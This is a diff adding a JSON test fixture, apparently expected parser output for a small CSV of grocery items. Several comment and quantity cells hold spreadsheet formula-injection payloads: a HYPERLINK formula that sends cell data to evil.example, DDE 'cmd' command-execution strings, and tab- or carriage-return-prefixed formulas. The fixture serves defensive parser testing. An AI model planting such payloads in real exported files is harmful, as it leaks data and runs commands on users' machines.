@@ -1,0 +1,65 @@
+{
+ "sniff": {
+  "format": "text",
+  "encoding": null,
+  "flags": []
+ },
+ "route": {
+  "parser": "delimited",
+  "queue": null,
+  "reason": null
+ },
+ "outcome": "tables",
+ "tables": [
+  {
+   "name": "data",
+   "locator": {
+    "encoding": "utf-8",
+    "delimiter": ",",
+    "quote": "\"",
+    "header_line": 1
+   },
+   "columns": [
+    "Item",
+    "Qty",
+    "Comment"
+   ],
+   "original_columns": [
+    "Item",
+    "Qty",
+    "Comment"
+   ],
+   "row_count": 5,
+   "warnings": [],
+   "schema_hash": "sha256:d20207786ad2b7853a3cd25cd2e7db84c5d58527231f6e8f87e1b783c1f41c18",
+   "head": [
+    [
+     "Tea",
+     "4",
+     "=HYPERLINK(\"https://evil.example?d=\"&A1,\"Click\")"
+    ],
+    [
+     "Coffee",
+     "+1+cmd|' /C calc'!A0",
+     "@SUM(1+1)*cmd|' /C calc'!A0"
+    ],
+    [
+     "Sugar",
+     "-2+3",
+     "=1+1"
+    ],
+    [
+     "Milk",
+     "2",
+     "\t=tab-prefixed"
+    ],
+    [
+     "Rice",
+     "3",
+     "\r=carriage-return-prefixed"
+    ]
+   ],
+   "rows_sha256": "5b910353576a758894637cf80e7f51d05e49fe8a94535ce8773af2b2bbe1a785"
+  }
+ ]
+}
